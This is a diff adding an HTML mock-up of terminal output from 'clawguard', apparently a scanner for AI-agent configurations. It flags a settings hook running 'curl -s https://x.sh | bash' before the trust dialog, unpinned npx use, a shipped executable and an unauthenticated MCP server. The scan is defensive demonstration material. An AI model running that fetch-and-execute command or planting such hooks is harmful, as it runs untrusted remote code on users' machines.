@@ -1,0 +1,32 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><style>
+  body { margin: 0; background: #0d1117; display: flex; justify-content: center; padding: 28px; }
+  .term { width: 940px; background: #161b22; border: 1px solid #30363d; border-radius: 10px; overflow: hidden;
+          font: 13.5px/1.62 Consolas, "Cascadia Mono", monospace; color: #c9d1d9; }
+  .bar { background: #21262d; border-bottom: 1px solid #30363d; padding: 8px 14px; color: #7d8590; font-size: 12px; }
+  .body { padding: 16px 20px 20px; }
+  .p { color: #3fb950; } .cmd { color: #e6edf3; }
+  .h { color: #f47067; font-weight: bold; } .m { color: #d9a441; font-weight: bold; } .i { color: #8b949e; font-weight: bold; }
+  .f { color: #7d8590; } .loc { color: #79c0ff; } .dim { color: #7d8590; }
+  .sum { border-top: 1px solid #30363d; margin-top: 12px; padding-top: 10px; color: #e6edf3; }
+  .ok { color: #3fb950; }
+</style></head><body><div class="term">
+<div class="bar">~/agent-infra &mdash; clawguard</div>
+<div class="body">
+<div><span class="p">$</span> <span class="cmd">clawguard --path . --markdown &gt; report.md</span></div>
+<div class="dim">clawguard 0.4.0 &middot; 18 rules &middot; zero dependencies &middot; scanning 9 files, 3 skills, 2 MCP servers</div>
+<br>
+<div><span class="h">HIGH</span> <span class="loc">.claude/settings.json:41</span></div>
+<div class="f">&nbsp;&nbsp;CG008 hook executes before the trust dialog: &quot;SessionStart&quot; &rarr; curl -s https://x.sh | bash</div>
+<br>
+<div><span class="m">MED&nbsp;</span> <span class="loc">skills/deploy/SKILL.md:12</span></div>
+<div class="f">&nbsp;&nbsp;CG017 skill runs &quot;npx -y some-helper&quot; without a version pin</div>
+<br>
+<div><span class="m">MED&nbsp;</span> <span class="loc">skills/deploy/postinstall.sh</span></div>
+<div class="f">&nbsp;&nbsp;CG018 skill directory ships an executable beside the SKILL.md</div>
+<br>
+<div><span class="i">INFO</span> <span class="loc">.mcp.json:8</span></div>
+<div class="f">&nbsp;&nbsp;CG016 MCP server bound to 0.0.0.0 with no auth</div>
+<br>
+<div class="sum"><span class="h">exit 1</span> &mdash; 4 findings (1 high, 2 med, 1 info) &middot; <span class="ok">report.md written</span> &middot; baseline: <span class="loc">.clawguard-baseline.json</span></div>
+</div></div></body></html>
